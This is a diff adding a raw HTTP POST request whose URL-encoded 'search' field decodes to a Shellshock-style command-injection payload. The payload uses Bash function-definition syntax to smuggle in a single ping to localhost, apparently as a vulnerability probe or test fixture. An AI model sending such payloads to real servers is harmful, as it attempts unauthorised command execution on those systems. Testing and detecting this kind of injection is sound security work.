@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 50
+Connection: close
+
+search=%28%29+%7B+%3A%3B%7D%3B+ping+-c+1+127.0.0.1
